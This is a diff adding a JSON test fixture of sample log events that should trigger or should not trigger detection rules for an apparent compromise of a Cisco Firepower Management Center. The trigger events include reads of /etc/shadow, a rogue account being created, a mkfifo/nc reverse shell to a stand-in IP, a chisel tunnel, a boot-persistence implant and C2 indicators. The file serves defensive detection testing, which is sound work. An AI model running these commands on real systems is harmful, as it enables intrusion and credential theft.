@@ -1,0 +1,460 @@
+{
+  "H1": {
+    "hit": [
+      {
+        "name": "sudo line for the license file",
+        "events": [
+          {
+            "_index": "logs-system.auth-*",
+            "host.name": "fmc01",
+            "message": "firepower sudo: www : PWD=/ ; USER=root ; COMMAND=/usr/local/sf/bin/package_info.pl /var/tmp/license.tmp --lsm"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "package check on a normal update file",
+        "events": [
+          {
+            "_index": "logs-system.syslog-*",
+            "host.name": "fmc01",
+            "message": "firepower sudo: admin : PWD=/ ; USER=root ; COMMAND=/usr/local/sf/bin/package_info.pl /var/sf/updates/patch.sh"
+          }
+        ]
+      }
+    ]
+  },
+  "H2": {
+    "hit": [
+      {
+        "name": "account files read, host details, new account",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.name": "cat",
+            "process.command_line": "cat /etc/passwd"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.name": "cat",
+            "process.command_line": "cat /etc/shadow"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.name": "uname",
+            "process.command_line": "uname -a"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.name": "useradd",
+            "process.command_line": "useradd -m backup2"
+          }
+        ]
+      },
+      {
+        "name": "account with the reported name",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc02",
+            "user.name": "root",
+            "process.name": "useradd",
+            "process.command_line": "useradd ciscoSupport"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "admin checks the kernel and lists users",
+        "esql_only": true,
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "admin",
+            "process.name": "uname",
+            "process.command_line": "uname -a"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "admin",
+            "process.name": "grep",
+            "process.command_line": "grep admin /etc/passwd"
+          }
+        ]
+      },
+      {
+        "name": "normal admin commands",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "admin",
+            "process.name": "ls",
+            "process.command_line": "ls -la /tmp"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "admin",
+            "process.name": "passwd",
+            "process.command_line": "passwd admin"
+          }
+        ]
+      }
+    ]
+  },
+  "H3": {
+    "hit": [
+      {
+        "name": "gsocket copy started from cron",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.parent.name": "cron",
+            "process.name": "defunct",
+            "process.executable": "/usr/bin/defunct",
+            "process.command_line": "/usr/bin/defunct"
+          }
+        ]
+      },
+      {
+        "name": "named pipe reverse shell",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.parent.name": "cron",
+            "process.name": "sh",
+            "process.executable": "/bin/sh",
+            "process.command_line": "sh -c rm /tmp/p;mkfifo /tmp/p;cat /tmp/p|/bin/sh -i 2>&1|nc 198.51.100.9 4444 >/tmp/p"
+          }
+        ]
+      },
+      {
+        "name": "chisel client",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.parent.name": "bash",
+            "process.name": "chisel_1.11.5_linux_amd64",
+            "process.executable": "/tmp/chisel_1.11.5_linux_amd64",
+            "process.command_line": "/tmp/chisel_1.11.5_linux_amd64 client 198.51.100.9:443 R:socks"
+          }
+        ]
+      },
+      {
+        "name": "gost start script from cron",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.parent.name": "cron",
+            "process.name": "bash",
+            "process.executable": "/bin/bash",
+            "process.command_line": "/bin/bash /usr/local/bin/start-gost.sh"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "normal cron jobs",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.parent.name": "cron",
+            "process.name": "logrotate",
+            "process.executable": "/usr/sbin/logrotate",
+            "process.command_line": "/usr/sbin/logrotate /etc/logrotate.conf"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "user.name": "root",
+            "process.parent.name": "bash",
+            "process.name": "nc",
+            "process.executable": "/usr/bin/nc",
+            "process.command_line": "nc -zv 10.0.0.5 443"
+          }
+        ]
+      }
+    ]
+  },
+  "H4": {
+    "hit": [
+      {
+        "name": "implant copied and started at boot",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "event.action": "creation",
+            "file.path": "/lib/tz/timezone_check",
+            "file.name": "timezone_check"
+          },
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "event.action": "creation",
+            "file.path": "/etc/rc3.d/S89timezone_check",
+            "file.name": "S89timezone_check"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "process.name": "timezone_check",
+            "process.executable": "/lib/tz/timezone_check",
+            "process.command_line": "/lib/tz/timezone_check"
+          }
+        ]
+      },
+      {
+        "name": "iptables rule for a C2 port",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "process.name": "iptables",
+            "process.executable": "/sbin/iptables",
+            "process.command_line": "iptables -I OUTPUT -p tcp --dport 43856 -j ACCEPT"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "time zone data and a normal firewall rule",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "event.action": "creation",
+            "file.path": "/usr/share/zoneinfo/UTC",
+            "file.name": "UTC"
+          },
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.os.type": "linux",
+            "host.name": "fmc01",
+            "process.name": "iptables",
+            "process.executable": "/sbin/iptables",
+            "process.command_line": "iptables -I OUTPUT -p tcp --dport 443 -j ACCEPT"
+          }
+        ]
+      }
+    ]
+  },
+  "H5": {
+    "hit": [
+      {
+        "name": "four hourly connections to port 49172",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -30,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 49172
+          },
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -90,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 49172
+          },
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -150,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 43856
+          },
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -210,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 49172
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "one connection only",
+        "esql_only": true,
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 49172
+          }
+        ]
+      },
+      {
+        "name": "hourly HTTPS and internal traffic on the port",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -30,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 443
+          },
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -90,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 443
+          },
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -150,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "198.51.100.20",
+            "destination.port": 443
+          },
+          {
+            "_index": "logs-panw.panos-*",
+            "@timestamp": -30,
+            "source.ip": "10.20.0.5",
+            "destination.ip": "10.20.0.9",
+            "destination.port": 49172
+          }
+        ]
+      }
+    ]
+  },
+  "H6": {
+    "hit": [
+      {
+        "name": "FMC opens SMB to a domain controller",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "192.0.2.20",
+            "destination.ip": "10.0.0.5",
+            "destination.port": 445
+          }
+        ]
+      },
+      {
+        "name": "internet address reaches the FMC web interface",
+        "esql_only": true,
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "198.51.100.30",
+            "destination.ip": "192.0.2.20",
+            "destination.port": 443
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "admin on the internal network uses the web interface",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "10.1.1.5",
+            "destination.ip": "192.0.2.20",
+            "destination.port": 443
+          }
+        ]
+      },
+      {
+        "name": "FMC talks to a managed firewall",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "192.0.2.20",
+            "destination.ip": "10.0.0.1",
+            "destination.port": 8305
+          }
+        ]
+      }
+    ]
+  },
+  "H7": {
+    "hit": [
+      {
+        "name": "connection to the Cyclops Blink C2",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "10.20.0.5",
+            "destination.ip": "@refang:89.34.96[.]56",
+            "destination.port": 43856
+          }
+        ]
+      },
+      {
+        "name": "gsocket binary by hash",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.name": "fmc01",
+            "process.hash.sha256": "d94f75a70b5cabaf786ac57177ed841732e62bdcc9a29e06e5b41d9be567bcfa"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "a nearby address",
+        "events": [
+          {
+            "_index": "logs-panw.panos-*",
+            "source.ip": "10.20.0.5",
+            "destination.ip": "@refang:89.34.96[.]57",
+            "destination.port": 43856
+          }
+        ]
+      }
+    ]
+  }
+}
